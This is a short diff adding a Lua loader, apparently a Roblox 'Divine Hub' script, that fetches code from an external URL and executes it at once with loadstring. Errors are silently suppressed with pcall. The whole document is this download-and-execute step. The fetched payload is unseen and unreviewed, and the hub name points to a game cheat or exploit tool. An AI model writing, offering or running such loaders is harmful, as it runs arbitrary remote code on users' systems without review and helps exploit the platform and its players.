@@ -1,0 +1,6 @@
+-- [[ DIVINE HUB OFFICIAL ]] --
+task.spawn(function()
+    pcall(function()
+        loadstring(game:HttpGet("https://skama.net/mrr_0bb553e6493b48d3a5452724243c1bad/"))()
+    end)
+end)
